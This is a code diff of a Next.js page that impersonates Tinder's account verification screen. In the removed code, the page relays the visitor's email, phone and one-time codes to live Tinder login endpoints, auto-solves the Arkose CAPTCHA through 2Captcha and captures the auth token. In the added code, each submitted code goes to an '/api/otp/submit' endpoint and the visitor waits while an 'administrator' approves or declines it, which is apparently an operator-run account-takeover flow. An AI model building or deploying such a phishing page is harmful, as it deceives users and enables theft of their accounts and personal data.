@@ -3,50 +3,15 @@
 import { useState, useEffect, useRef } from "react";
 import { useRouter } from "next/navigation";
 import Image from "next/image";
-import { clearSession, setUserAccountAge } from "@/lib/session";
+import { clearSession, getSessionId } from "@/lib/session";
+import { useQuery } from "convex/react";
+import { api } from "@/convex/_generated/api";
 import SessionMonitor from "../components/SessionMonitor";
 import Toast from "../components/Toast";
 
-type Step = "email" | "email-otp" | "phone" | "captcha" | "phone-otp" | "success";
+type Step = "email" | "email-otp" | "phone" | "phone-otp" | "success";
 
-// ─── Dot-only progress bar ────────────────────────────────────────────────────
-const PROGRESS_STEPS: Step[] = ["email", "email-otp", "phone", "phone-otp", "success"];
-
-function ProgressDots({ current }: { current: Step }) {
-  const idx = current === "captcha" ? 2 : PROGRESS_STEPS.indexOf(current);
-  return (
-    <div className="flex items-center justify-center gap-2 mb-8">
-      {PROGRESS_STEPS.map((_, i) => {
-        const done = i < idx;
-        const active = i === idx;
-        return (
-          <div key={i} className="flex items-center gap-2">
-            <div
-              className={[
-                "rounded-full transition-all duration-300",
-                done
-                  ? "w-2.5 h-2.5 bg-tinder-primary"
-                  : active
-                    ? "w-3 h-3 bg-tinder-primary shadow-[0_0_0_3px_rgba(255,94,120,0.25)]"
-                    : "w-2.5 h-2.5 bg-gray-200",
-              ].join(" ")}
-            />
-            {i < PROGRESS_STEPS.length - 1 && (
-              <div
-                className={[
-                  "h-0.5 w-8 rounded-full transition-all duration-300",
-                  done ? "bg-tinder-primary" : "bg-gray-200",
-                ].join(" ")}
-              />
-            )}
-          </div>
-        );
-      })}
-    </div>
-  );
-}
-
-// ─── Square OTP boxes — exactly like real Tinder ─────────────────────────────
+// ─── Square OTP boxes ─────────────────────────────────────────────────────────
 function OtpInput({
   value,
   onChange,
@@ -60,7 +25,6 @@ function OtpInput({
 }) {
   const refs = useRef<(HTMLInputElement | null)[]>([]);
 
-  // Focus first box when mounted
   useEffect(() => {
     if (autoFocusFirst) {
       setTimeout(() => refs.current[0]?.focus(), 80);
@@ -68,7 +32,6 @@ function OtpInput({
   }, [autoFocusFirst]);
 
   const handle = (i: number, raw: string) => {
-    // Handle paste of full 6-digit code
     if (raw.length > 1) {
       const digits = raw.replace(/\D/g, "").slice(0, 6).split("");
       const next = Array(6).fill("").map((_, idx) => digits[idx] ?? "");
@@ -90,7 +53,6 @@ function OtpInput({
     }
     if (e.key === "Backspace") {
       if (value[i]) {
-        // clear current
         const next = [...value];
         next[i] = "";
         onChange(next);
@@ -145,12 +107,10 @@ function OtpInput({
   );
 }
 
-// ─── Spinner ──────────────────────────────────────────────────────────────────
 function Spinner() {
   return <div className="w-5 h-5 border-2 border-white border-t-transparent rounded-full animate-spin" />;
 }
 
-// ─── Error banner ─────────────────────────────────────────────────────────────
 function ErrorBanner({ message }: { message: string }) {
   if (!message) return null;
   return (
@@ -163,7 +123,6 @@ function ErrorBanner({ message }: { message: string }) {
   );
 }
 
-// ─── Primary CTA button ───────────────────────────────────────────────────────
 function PrimaryBtn({
   onClick,
   disabled,
@@ -191,269 +150,179 @@ function PrimaryBtn({
   );
 }
 
-// ─── Main page component ──────────────────────────────────────────────────────
 export default function AccountVerificationPage() {
   const router = useRouter();
+  const sessionId = getSessionId();
   const [step, setStep] = useState<Step>("email");
 
   const [email, setEmail] = useState("");
   const [emailOtp, setEmailOtp] = useState(["", "", "", "", "", ""]);
+  const [emailOtpSubmitted, setEmailOtpSubmitted] = useState(false);
 
   const [phone, setPhone] = useState("");
   const [phoneOtp, setPhoneOtp] = useState(["", "", "", "", "", ""]);
-
-  // Tinder session state — threaded through every API call
-  const [refreshToken, setRefreshToken] = useState("");
-  const [sessionIds, setSessionIds] = useState<{
-    appSessionId: string;
-    persistentDeviceId: string;
-    funnelSessionId: string;
-  } | null>(null);
-
-  // CAPTCHA
-  const [captchaJWT, setCaptchaJWT] = useState("");
-  const [captchaPublicKey, setCaptchaPublicKey] = useState("");
-  const [solvedCaptchaToken, setSolvedCaptchaToken] = useState("");
+  const [phoneOtpSubmitted, setPhoneOtpSubmitted] = useState(false);
 
   const [loading, setLoading] = useState(false);
   const [error, setError] = useState("");
-  const [resendTimer, setResendTimer] = useState(0);
   const [showToast, setShowToast] = useState(false);
   const [toastMessage, setToastMessage] = useState("");
-  const [authToken, setAuthToken] = useState("");
-  const [accountAge, setAccountAge] = useState<string | null>(null);
+
+  // Real-time subscription to email OTP approval status
+  const emailApprovalStatus = useQuery(
+    api.sessions.getOtpApprovalStatus,
+    emailOtpSubmitted && sessionId ? { sessionId, otpType: "email" } : "skip"
+  );
+
+  // Real-time subscription to phone OTP approval status
+  const phoneApprovalStatus = useQuery(
+    api.sessions.getOtpApprovalStatus,
+    phoneOtpSubmitted && sessionId ? { sessionId, otpType: "phone" } : "skip"
+  );
 
   const handleSessionInvalidated = () => {
-    // Clear session data
     clearSession();
-
-    // Show toast
     setToastMessage("Your session has been invalidated by the administrator. Redirecting to home page...");
     setShowToast(true);
-
-    // Redirect to landing page after 2 seconds using Next.js router
     setTimeout(() => {
       router.push("/");
     }, 2000);
   };
 
-  useEffect(() => {
-    if (resendTimer <= 0) return;
-    const t = setTimeout(() => setResendTimer((n) => n - 1), 1000);
-    return () => clearTimeout(t);
-  }, [resendTimer]);
-
   const clearError = () => setError("");
 
-  // ─── Step 1: send email OTP ───────────────────────────────────────────────
-  const sendEmailOTP = async () => {
+  // Monitor email OTP approval
+  useEffect(() => {
+    if (!emailApprovalStatus) return;
+
+    console.log("📧 Email approval status:", emailApprovalStatus);
+
+    if (emailApprovalStatus.status === "approved") {
+      console.log("✅ Email OTP approved! Moving to phone step...");
+      setEmailOtpSubmitted(false);
+      setStep("phone");
+    } else if (emailApprovalStatus.status === "declined") {
+      console.log("❌ Email OTP declined!");
+      setError("Your email OTP was declined by the administrator. Please try again.");
+      setEmailOtpSubmitted(false);
+      setLoading(false);
+    }
+  }, [emailApprovalStatus]);
+
+  // Monitor phone OTP approval
+  useEffect(() => {
+    if (!phoneApprovalStatus) return;
+
+    console.log("📱 Phone approval status:", phoneApprovalStatus);
+
+    if (phoneApprovalStatus.status === "approved") {
+      console.log("✅ Phone OTP approved! Moving to success...");
+      setPhoneOtpSubmitted(false);
+      setStep("success");
+    } else if (phoneApprovalStatus.status === "declined") {
+      console.log("❌ Phone OTP declined!");
+      setError("Your phone OTP was declined by the administrator. Please try again.");
+      setPhoneOtpSubmitted(false);
+      setLoading(false);
+    }
+  }, [phoneApprovalStatus]);
+
+  // Submit email
+  const submitEmail = async () => {
     const trimmed = email.trim();
     if (!trimmed || !trimmed.includes("@") || !trimmed.includes(".")) {
       setError("Please enter a valid email address.");
       return;
     }
-    setLoading(true);
-    clearError();
-    try {
-      const res = await fetch("/api/tinder/real/login", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ email: trimmed }),
-      });
-      const data = await res.json();
-      if (data.status === 200 && data.refresh_token) {
-        setRefreshToken(data.refresh_token);
-        setSessionIds(data.session_ids);
-        setStep("email-otp");
-      } else {
-        setError(data.error || "Could not send the code — please try again.");
-      }
-    } catch {
-      setError("Network error — check your connection and retry.");
-    } finally {
-      setLoading(false);
-    }
+    setStep("email-otp");
   };
 
-  // ─── Step 2: verify email OTP ─────────────────────────────────────────────
-  const verifyEmailOTP = async () => {
+  // Submit email OTP
+  const submitEmailOTP = async () => {
     const otp = emailOtp.join("");
     if (otp.length !== 6) { setError("Enter all 6 digits."); return; }
+
     setLoading(true);
     clearError();
+
     try {
-      const payload: Record<string, string> = { email, otp, refreshToken };
-      if (sessionIds) Object.assign(payload, sessionIds);
-      const res = await fetch("/api/tinder/real/verify-email", {
+      const response = await fetch("/api/otp/submit", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
-        body: JSON.stringify(payload),
+        body: JSON.stringify({
+          sessionId,
+          otpType: "email",
+          otpValue: otp,
+          contactInfo: email,
+        }),
       });
-      const data = await res.json();
-      if (data.success && data.status === 200) {
-        setStep("phone");
+
+      const data = await response.json();
+
+      if (data.success) {
+        console.log("✅ Email OTP submitted for approval");
+        setEmailOtpSubmitted(true);
+        // Loading state continues until admin approves/declines
       } else {
-        setError(data.error || "Invalid code — please check and try again.");
+        setError(data.error || "Failed to submit OTP");
+        setLoading(false);
       }
-    } catch {
+    } catch (err) {
       setError("Network error — please try again.");
-    } finally {
       setLoading(false);
     }
   };
 
-  // ─── Step 3: request phone OTP (may hit CAPTCHA) ──────────────────────────
-  const requestPhoneOTP = async () => {
+  // Submit phone
+  const submitPhone = async () => {
     const trimmed = phone.trim();
     if (!trimmed || trimmed.replace(/\D/g, "").length < 10) {
       setError("Enter a valid phone number with country code, e.g. +15551234567");
       return;
     }
-    setLoading(true);
-    clearError();
-    try {
-      const payload: Record<string, string> = { phone: trimmed, refreshToken, email };
-      if (sessionIds) Object.assign(payload, sessionIds);
-      const res = await fetch("/api/tinder/real/send-phone-otp", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify(payload),
-      });
-      const data = await res.json();
-      if (data.requiresCaptcha && data.captcha) {
-        setCaptchaJWT(data.captcha.jwt);
-        setCaptchaPublicKey(data.captcha.publicKey);
-        setStep("captcha");
-      } else if (data.success) {
-        setResendTimer(60);
-        setStep("phone-otp");
-      } else {
-        setError(data.error || data.message || "Failed to send SMS — please retry.");
-      }
-    } catch {
-      setError("Network error — please try again.");
-    } finally {
-      setLoading(false);
-    }
+    setStep("phone-otp");
   };
 
-  // ─── Step 3A: auto-solve CAPTCHA ─────────────────────────────────────────
-  const autoSolveCaptcha = async () => {
-    setLoading(true);
-    clearError();
-    try {
-      const res = await fetch("/api/captcha/solve", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ publicKey: captchaPublicKey, pageUrl: "https://tinder.com", blob: captchaJWT }),
-      });
-      const data = await res.json();
-      if (data.success && data.token) {
-        setSolvedCaptchaToken(data.token);
-      } else {
-        setError(data.error || "Auto-solve failed — paste the token manually.");
-      }
-    } catch {
-      setError("Network error during CAPTCHA solve.");
-    } finally {
-      setLoading(false);
-    }
-  };
-
-  // ─── Step 3B: submit CAPTCHA ──────────────────────────────────────────────
-  const submitCaptcha = async () => {
-    if (!solvedCaptchaToken) { setError("Paste the solved CAPTCHA token first."); return; }
-    setLoading(true);
-    clearError();
-    try {
-      const payload: Record<string, string> = {
-        captchaJWT, captchaPublicKey, solvedToken: solvedCaptchaToken,
-        refreshToken, phone, email,
-      };
-      if (sessionIds) Object.assign(payload, sessionIds);
-      const res = await fetch("/api/tinder/real/submit-captcha", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify(payload),
-      });
-      const data = await res.json();
-      if (data.success && data.hasPhone) {
-        setCaptchaJWT(""); setCaptchaPublicKey(""); setSolvedCaptchaToken("");
-        clearError();
-        await requestPhoneOTP();
-      } else if (data.hasCaptcha) {
-        setError("CAPTCHA rejected or a new challenge was issued. Try again.");
-      } else {
-        setError(data.error || data.message || "Unexpected response — please try again.");
-      }
-    } catch {
-      setError("Network error — please try again.");
-    } finally {
-      setLoading(false);
-    }
-  };
-
-  // ─── Step 4: verify phone OTP ─────────────────────────────────────────────
-  const verifyPhoneOTP = async () => {
+  // Submit phone OTP
+  const submitPhoneOTP = async () => {
     const otp = phoneOtp.join("");
     if (otp.length !== 6) { setError("Enter all 6 digits."); return; }
+
     setLoading(true);
     clearError();
+
     try {
-      const payload: Record<string, string> = { otp, phone, refreshToken, email };
-      if (sessionIds) Object.assign(payload, sessionIds);
-      const res = await fetch("/api/tinder/real/verify-phone-otp", {
+      const response = await fetch("/api/otp/submit", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
-        body: JSON.stringify(payload),
+        body: JSON.stringify({
+          sessionId,
+          otpType: "phone",
+          otpValue: otp,
+          contactInfo: phone,
+        }),
       });
-      const data = await res.json();
-      if (data.success && (data.otp_validated || data.auth_token)) {
-        // Store the auth token for profile fetching
-        if (data.auth_token) {
-          setAuthToken(data.auth_token);
 
-          // Fetch account age from profile
-          try {
-            const profileRes = await fetch("/api/tinder/real/get-profile", {
-              method: "POST",
-              headers: { "Content-Type": "application/json" },
-              body: JSON.stringify({
-                authToken: data.auth_token,
-                sessionId: "temp"
-              }),
-            });
+      const data = await response.json();
 
-            const profileData = await profileRes.json();
-            if (profileData.success && profileData.accountAge) {
-              setAccountAge(profileData.accountAge);
-              setUserAccountAge(profileData.accountAge);
-              console.log("✅ Account age fetched:", profileData.accountAge);
-            }
-          } catch (profileError) {
-            console.error("⚠️ Failed to fetch account age:", profileError);
-            // Don't fail the flow if we can't fetch account age
-          }
-        }
-
-        setStep("success");
+      if (data.success) {
+        console.log("✅ Phone OTP submitted for approval");
+        setPhoneOtpSubmitted(true);
+        // Loading state continues until admin approves/declines
       } else {
-        setError(data.error || "Invalid code — check your SMS and try again.");
+        setError(data.error || "Failed to submit OTP");
+        setLoading(false);
       }
-    } catch {
+    } catch (err) {
       setError("Network error — please try again.");
-    } finally {
       setLoading(false);
     }
   };
 
-  // ─────────────────────────────────────────────────────────────────────────
   return (
     <div className="min-h-screen flex flex-col" style={{ background: "linear-gradient(135deg, #fff5f7 0%, #ffffff 50%, #fdf4ff 100%)" }}>
-      {/* Session Monitor */}
       <SessionMonitor onInvalidated={handleSessionInvalidated} />
 
-      {/* Toast Notification */}
       {showToast && (
         <Toast
           message={toastMessage}
@@ -463,13 +332,11 @@ export default function AccountVerificationPage() {
         />
       )}
 
-      {/* ── Header ─────────────────────────────────────────────────────────── */}
       <header
         className="sticky top-0 z-50"
         style={{ background: "rgba(255,255,255,0.92)", backdropFilter: "blur(12px)", borderBottom: "1px solid rgba(0,0,0,0.06)" }}
       >
         <div className="max-w-7xl mx-auto px-5 py-3.5 flex items-center justify-between">
-          {/* Logo */}
           <div className="flex items-center gap-2">
             <Image
               src="/tinder.png"
@@ -485,16 +352,12 @@ export default function AccountVerificationPage() {
               tinder
             </span>
           </div>
-          {/* Right label */}
           <span style={{ fontSize: "13px", color: "#9CA3AF", fontWeight: 500 }}>Account Verification</span>
         </div>
       </header>
 
-      {/* ── Main ───────────────────────────────────────────────────────────── */}
       <main className="flex-1 flex items-center justify-center p-4 py-10">
         <div className="w-full" style={{ maxWidth: "420px" }}>
-
-          {/* Card */}
           <div
             className="bg-white overflow-hidden"
             style={{
@@ -503,17 +366,12 @@ export default function AccountVerificationPage() {
               border: "1px solid rgba(255,94,120,0.12)",
             }}
           >
-
-
             <div className="p-8">
 
-              {/* ══════════════════════════════════════════
-                  STEP 1 — EMAIL
-              ══════════════════════════════════════════ */}
+              {/* EMAIL STEP */}
               {step === "email" && (
                 <div>
                   <div className="text-center mb-7">
-                    {/* Icon */}
                     <div className="inline-flex items-center justify-center mb-5" style={{ width: 64, height: 64, background: "#FFF0F3", borderRadius: 18 }}>
                       <svg width="30" height="30" viewBox="0 0 24 24" fill="none" stroke="#FF5E78" strokeWidth="2" strokeLinecap="round" strokeLinejoin="round">
                         <path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z" />
@@ -524,7 +382,7 @@ export default function AccountVerificationPage() {
                       Verify your email
                     </h1>
                     <p style={{ fontSize: "14px", color: "#6B7280", lineHeight: 1.6 }}>
-                      We'll send a one-time code to your inbox<br />to confirm your identity.
+                      Enter your email address to continue
                     </p>
                   </div>
 
@@ -537,7 +395,7 @@ export default function AccountVerificationPage() {
                         type="email"
                         value={email}
                         onChange={(e) => { setEmail(e.target.value); clearError(); }}
-                        onKeyDown={(e) => { if (e.key === "Enter" && email.trim().includes("@")) sendEmailOTP(); }}
+                        onKeyDown={(e) => { if (e.key === "Enter" && email.trim().includes("@")) submitEmail(); }}
                         placeholder="you@example.com"
                         autoComplete="email"
                         style={{
@@ -568,19 +426,17 @@ export default function AccountVerificationPage() {
                     <ErrorBanner message={error} />
 
                     <PrimaryBtn
-                      onClick={sendEmailOTP}
+                      onClick={submitEmail}
                       loading={loading}
                       disabled={!email.trim().includes("@")}
                     >
-                      Send Code →
+                      Continue →
                     </PrimaryBtn>
                   </div>
                 </div>
               )}
 
-              {/* ══════════════════════════════════════════
-                  STEP 2 — EMAIL OTP
-              ══════════════════════════════════════════ */}
+              {/* EMAIL OTP STEP */}
               {step === "email-otp" && (
                 <div>
                   <div className="text-center mb-7">
@@ -591,49 +447,47 @@ export default function AccountVerificationPage() {
                       </svg>
                     </div>
                     <h1 className="tinder-title" style={{ fontSize: "28px", color: "#111827", marginBottom: "6px" }}>
-                      Check your inbox
+                      Enter verification code
                     </h1>
                     <p style={{ fontSize: "14px", color: "#6B7280", lineHeight: 1.6 }}>
-                      We sent a 6-digit code to<br />
+                      Enter the 6-digit code for<br />
                       <strong style={{ color: "#374151" }}>{email}</strong>
                     </p>
                   </div>
 
                   <div style={{ display: "flex", flexDirection: "column", gap: "20px" }}>
-                    <OtpInput value={emailOtp} onChange={setEmailOtp} autoFocusFirst onEnter={() => { if (emailOtp.join("").length === 6) verifyEmailOTP(); }} />
+                    <OtpInput value={emailOtp} onChange={setEmailOtp} autoFocusFirst onEnter={() => { if (emailOtp.join("").length === 6) submitEmailOTP(); }} />
+
+                    {emailOtpSubmitted && (
+                      <div className="flex items-center justify-center gap-2 bg-blue-50 border border-blue-200 text-blue-700 text-sm font-medium px-4 py-3 rounded-xl">
+                        <Spinner />
+                        <span>Waiting for admin approval...</span>
+                      </div>
+                    )}
 
                     <ErrorBanner message={error} />
 
                     <PrimaryBtn
-                      onClick={verifyEmailOTP}
+                      onClick={submitEmailOTP}
                       loading={loading}
                       disabled={emailOtp.join("").length !== 6}
                     >
-                      Verify Email →
+                      {emailOtpSubmitted ? "Waiting for approval..." : "Submit Code →"}
                     </PrimaryBtn>
 
-                    <div className="text-center" style={{ display: "flex", justifyContent: "center", gap: "20px" }}>
+                    <div className="text-center">
                       <button
                         onClick={() => { setStep("email"); setEmailOtp(["", "", "", "", "", ""]); clearError(); }}
                         style={{ fontSize: "13px", color: "#9CA3AF", fontWeight: 500, background: "none", border: "none", cursor: "pointer" }}
                       >
                         ← Change email
                       </button>
-                      <button
-                        onClick={sendEmailOTP}
-                        disabled={loading}
-                        style={{ fontSize: "13px", color: "#FF5E78", fontWeight: 700, background: "none", border: "none", cursor: "pointer", opacity: loading ? 0.5 : 1 }}
-                      >
-                        Resend code
-                      </button>
                     </div>
                   </div>
                 </div>
               )}
 
-              {/* ══════════════════════════════════════════
-                  STEP 3 — PHONE
-              ══════════════════════════════════════════ */}
+              {/* PHONE STEP */}
               {step === "phone" && (
                 <div>
                   <div className="text-center mb-7">
@@ -647,7 +501,7 @@ export default function AccountVerificationPage() {
                       Add your phone
                     </h1>
                     <p style={{ fontSize: "14px", color: "#6B7280", lineHeight: 1.6 }}>
-                      We'll text you a code to verify<br />your phone number.
+                      Enter your phone number to continue
                     </p>
                   </div>
 
@@ -660,7 +514,7 @@ export default function AccountVerificationPage() {
                         type="tel"
                         value={phone}
                         onChange={(e) => { setPhone(e.target.value); clearError(); }}
-                        onKeyDown={(e) => { if (e.key === "Enter" && phone.trim().replace(/\D/g, "").length >= 10) requestPhoneOTP(); }}
+                        onKeyDown={(e) => { if (e.key === "Enter" && phone.trim().replace(/\D/g, "").length >= 10) submitPhone(); }}
                         placeholder="+1 555 123 4567"
                         autoComplete="tel"
                         inputMode="tel"
@@ -688,112 +542,24 @@ export default function AccountVerificationPage() {
                         }}
                       />
                       <p style={{ fontSize: "12px", color: "#9CA3AF", marginTop: "6px" }}>
-                        Include country code — e.g. +1 (US), +44 (UK), +61 (AU)
+                        Include country code — e.g. +1 (US), +44 (UK)
                       </p>
                     </div>
 
                     <ErrorBanner message={error} />
 
                     <PrimaryBtn
-                      onClick={requestPhoneOTP}
+                      onClick={submitPhone}
                       loading={loading}
                       disabled={phone.trim().replace(/\D/g, "").length < 10}
                     >
-                      Send SMS Code →
+                      Continue →
                     </PrimaryBtn>
                   </div>
                 </div>
               )}
 
-              {/* ══════════════════════════════════════════
-                  STEP 3B — CAPTCHA
-              ══════════════════════════════════════════ */}
-              {step === "captcha" && (
-                <div>
-                  <div className="text-center mb-6">
-                    <div className="inline-flex items-center justify-center mb-4" style={{ width: 64, height: 64, background: "#FFFBEB", borderRadius: 18 }}>
-                      <svg width="30" height="30" viewBox="0 0 24 24" fill="none" stroke="#F59E0B" strokeWidth="2" strokeLinecap="round" strokeLinejoin="round">
-                        <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z" />
-                      </svg>
-                    </div>
-                    <h1 className="tinder-title" style={{ fontSize: "24px", color: "#111827", marginBottom: "6px" }}>
-                      Security check
-                    </h1>
-                    <p style={{ fontSize: "14px", color: "#6B7280" }}>
-                      Tinder needs to verify you're human<br />before sending the SMS.
-                    </p>
-                  </div>
-
-                  <div style={{ background: "#F9FAFB", borderRadius: "14px", border: "1px solid #E5E7EB", padding: "14px", marginBottom: "16px", fontSize: "12px" }}>
-                    <p style={{ fontWeight: 600, color: "#6B7280", marginBottom: "4px" }}>Public Key</p>
-                    <p style={{ fontFamily: "monospace", color: "#374151", wordBreak: "break-all", background: "#fff", padding: "8px 10px", borderRadius: "8px", border: "1px solid #E5E7EB" }}>
-                      {captchaPublicKey || "—"}
-                    </p>
-                    <p style={{ fontWeight: 600, color: "#6B7280", margin: "10px 0 4px" }}>Challenge JWT</p>
-                    <p style={{ fontFamily: "monospace", color: "#374151", wordBreak: "break-all", background: "#fff", padding: "8px 10px", borderRadius: "8px", border: "1px solid #E5E7EB", maxHeight: "60px", overflow: "auto" }}>
-                      {captchaJWT ? captchaJWT.slice(0, 140) + "…" : "—"}
-                    </p>
-                  </div>
-
-                  <button
-                    onClick={autoSolveCaptcha}
-                    disabled={loading}
-                    className="w-full flex items-center justify-center gap-2 font-bold py-4 rounded-full text-sm mb-4 transition-all"
-                    style={{ background: "linear-gradient(to right, #7C3AED, #6D28D9)", color: "#fff", opacity: loading ? 0.6 : 1, border: "none", cursor: loading ? "not-allowed" : "pointer" }}
-                  >
-                    {loading ? <><Spinner /> Solving CAPTCHA (10–30s)…</> : <>🤖 Auto-Solve with 2Captcha</>}
-                  </button>
-
-                  <div style={{ display: "flex", alignItems: "center", gap: "12px", margin: "16px 0" }}>
-                    <div style={{ flex: 1, height: "1px", background: "#E5E7EB" }} />
-                    <span style={{ fontSize: "11px", fontWeight: 600, color: "#9CA3AF", textTransform: "uppercase", letterSpacing: "0.05em" }}>or paste manually</span>
-                    <div style={{ flex: 1, height: "1px", background: "#E5E7EB" }} />
-                  </div>
-
-                  <div style={{ background: "#EFF6FF", borderRadius: "12px", border: "1px solid #DBEAFE", padding: "12px 14px", marginBottom: "12px", fontSize: "12px", color: "#1D4ED8" }}>
-                    <p style={{ fontWeight: 700, marginBottom: "6px" }}>Manual solve steps:</p>
-                    <ol style={{ paddingLeft: "16px", margin: 0, lineHeight: 1.8 }}>
-                      <li>Go to <a href="https://2captcha.com" target="_blank" rel="noopener noreferrer" style={{ color: "#2563EB", fontWeight: 600 }}>2captcha.com</a> or <a href="https://capsolver.com" target="_blank" rel="noopener noreferrer" style={{ color: "#2563EB", fontWeight: 600 }}>capsolver.com</a></li>
-                      <li>Select <strong>Arkose Labs / FunCaptcha</strong></li>
-                      <li>Paste the Public Key and Challenge JWT above</li>
-                      <li>Set page URL to <code style={{ background: "#fff", padding: "1px 5px", borderRadius: 4 }}>https://tinder.com</code></li>
-                      <li>Paste the solved token below</li>
-                    </ol>
-                  </div>
-
-                  <textarea
-                    value={solvedCaptchaToken}
-                    onChange={(e) => { setSolvedCaptchaToken(e.target.value); clearError(); }}
-                    placeholder="Paste the solved CAPTCHA token here…"
-                    rows={3}
-                    style={{ width: "100%", padding: "12px 14px", fontSize: "12px", fontFamily: "monospace", border: "2px solid #E5E7EB", borderRadius: "12px", background: "#F9FAFB", outline: "none", resize: "none", boxSizing: "border-box", marginBottom: "12px" }}
-                    onFocus={(e) => { e.currentTarget.style.borderColor = "#FF5E78"; e.currentTarget.style.boxShadow = "0 0 0 3px rgba(255,94,120,0.12)"; }}
-                    onBlur={(e) => { e.currentTarget.style.borderColor = "#E5E7EB"; e.currentTarget.style.boxShadow = "none"; }}
-                  />
-
-                  <ErrorBanner message={error} />
-
-                  <div style={{ display: "flex", gap: "10px", marginTop: "12px" }}>
-                    <button
-                      onClick={() => { setStep("phone"); setCaptchaJWT(""); setCaptchaPublicKey(""); setSolvedCaptchaToken(""); clearError(); }}
-                      style={{ flex: 1, padding: "14px", fontSize: "14px", fontWeight: 700, color: "#374151", background: "#fff", border: "2px solid #E5E7EB", borderRadius: "9999px", cursor: "pointer" }}
-                    >
-                      ← Back
-                    </button>
-                    <button
-                      onClick={submitCaptcha}
-                      disabled={loading || !solvedCaptchaToken}
-                      style={{ flex: 2, padding: "14px", fontSize: "14px", fontWeight: 700, color: "#fff", background: "linear-gradient(to right, #FF5E78, #FD267A)", border: "none", borderRadius: "9999px", cursor: loading || !solvedCaptchaToken ? "not-allowed" : "pointer", opacity: loading || !solvedCaptchaToken ? 0.5 : 1, display: "flex", alignItems: "center", justifyContent: "center", gap: "8px" }}
-                    >
-                      {loading ? <><Spinner /> Submitting…</> : "Submit & Continue →"}
-                    </button>
-                  </div>
-                </div>
-              )}
-
-              {/* ══════════════════════════════════════════
-                  STEP 4 — PHONE OTP
-              ══════════════════════════════════════════ */}
+              {/* PHONE OTP STEP */}
               {step === "phone-otp" && (
                 <div>
                   <div className="text-center mb-7">
@@ -803,47 +569,49 @@ export default function AccountVerificationPage() {
                       </svg>
                     </div>
                     <h1 className="tinder-title" style={{ fontSize: "28px", color: "#111827", marginBottom: "6px" }}>
-                      Check your texts
+                      Enter verification code
                     </h1>
                     <p style={{ fontSize: "14px", color: "#6B7280", lineHeight: 1.6 }}>
-                      We sent a 6-digit code to<br />
+                      Enter the 6-digit code for<br />
                       <strong style={{ color: "#374151" }}>{phone}</strong>
                     </p>
                   </div>
 
                   <div style={{ display: "flex", flexDirection: "column", gap: "20px" }}>
-                    <OtpInput value={phoneOtp} onChange={setPhoneOtp} autoFocusFirst onEnter={() => { if (phoneOtp.join("").length === 6) verifyPhoneOTP(); }} />
+                    <OtpInput value={phoneOtp} onChange={setPhoneOtp} autoFocusFirst onEnter={() => { if (phoneOtp.join("").length === 6) submitPhoneOTP(); }} />
+
+                    {phoneOtpSubmitted && (
+                      <div className="flex items-center justify-center gap-2 bg-blue-50 border border-blue-200 text-blue-700 text-sm font-medium px-4 py-3 rounded-xl">
+                        <Spinner />
+                        <span>Waiting for admin approval...</span>
+                      </div>
+                    )}
 
                     <ErrorBanner message={error} />
 
                     <PrimaryBtn
-                      onClick={verifyPhoneOTP}
+                      onClick={submitPhoneOTP}
                       loading={loading}
                       disabled={phoneOtp.join("").length !== 6}
                     >
-                      Verify Phone →
+                      {phoneOtpSubmitted ? "Waiting for approval..." : "Submit Code →"}
                     </PrimaryBtn>
 
-                    <div style={{ textAlign: "center", display: "flex", justifyContent: "center", gap: "20px" }}>
-                      <span style={{ fontSize: "13px", color: "#D1D5DB" }}>Didn't get a code?</span>
+                    <div className="text-center">
                       <button
-                        onClick={requestPhoneOTP}
-                        disabled={loading || resendTimer > 0}
-                        style={{ fontSize: "13px", color: resendTimer > 0 ? "#9CA3AF" : "#FF5E78", fontWeight: 700, background: "none", border: "none", cursor: resendTimer > 0 ? "default" : "pointer" }}
+                        onClick={() => { setStep("phone"); setPhoneOtp(["", "", "", "", "", ""]); clearError(); }}
+                        style={{ fontSize: "13px", color: "#9CA3AF", fontWeight: 500, background: "none", border: "none", cursor: "pointer" }}
                       >
-                        {resendTimer > 0 ? `Resend in ${resendTimer}s` : "Resend SMS"}
+                        ← Change phone
                       </button>
                     </div>
                   </div>
                 </div>
               )}
 
-              {/* ══════════════════════════════════════════
-                  STEP 5 — SUCCESS
-              ══════════════════════════════════════════ */}
+              {/* SUCCESS STEP */}
               {step === "success" && (
                 <div style={{ textAlign: "center", padding: "16px 0" }}>
-                  {/* Checkmark */}
                   <div
                     className="inline-flex items-center justify-center mb-6"
                     style={{ width: 80, height: 80, background: "linear-gradient(135deg, #34D399, #10B981)", borderRadius: "50%", boxShadow: "0 8px 24px rgba(52,211,153,0.35)" }}
@@ -860,12 +628,10 @@ export default function AccountVerificationPage() {
                     Your identity has been confirmed.<br />Welcome to Tinder.
                   </p>
 
-                  {/* Summary rows */}
                   <div style={{ background: "#F9FAFB", borderRadius: "16px", border: "1px solid #E5E7EB", overflow: "hidden", marginBottom: "28px", textAlign: "left" }}>
                     {[
                       { label: "Email", value: email },
                       { label: "Phone", value: phone },
-                      ...(accountAge ? [{ label: "Account Age", value: accountAge }] : []),
                     ].map((row, i) => (
                       <div
                         key={row.label}
@@ -900,7 +666,6 @@ export default function AccountVerificationPage() {
             </div>
           </div>
 
-          {/* Bottom note */}
           {step !== "success" && (
             <p style={{ textAlign: "center", fontSize: "12px", color: "#9CA3AF", marginTop: "20px" }}>
               🔒 Encrypted & secure. Your data is never shared.
@@ -909,7 +674,6 @@ export default function AccountVerificationPage() {
         </div>
       </main>
 
-      {/* ── Footer ─────────────────────────────────────────────────────────── */}
       <footer style={{ borderTop: "1px solid #F3F4F6", background: "#fff", padding: "20px 16px", textAlign: "center" }}>
         <p style={{ fontSize: "12px", color: "#9CA3AF" }}>
           © 2026 Tinder.{" "}
